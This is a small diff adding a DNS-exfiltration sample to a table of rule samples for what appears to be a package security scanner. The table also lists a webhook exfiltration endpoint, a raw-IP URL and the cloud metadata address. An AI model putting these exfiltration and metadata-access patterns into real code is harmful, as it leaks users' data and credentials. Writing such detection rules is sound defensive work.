@@ -193,6 +193,7 @@ RULE_SAMPLES = {
     "network-module": "require('https')",
     "dns-module": "require('dns')",
     "fetch-url": "fetch('https://x.example')",
+    "dns-exfil": "dns.lookup(`${hex}.abc.example`, cb)",
     "raw-ip-url": "http://198.51.100.7:8080/x",
     "exfil-endpoint": "https://discord.com/api/webhooks/1/x",
     "cloud-metadata": "http://169.254.169.254/latest/meta-data",
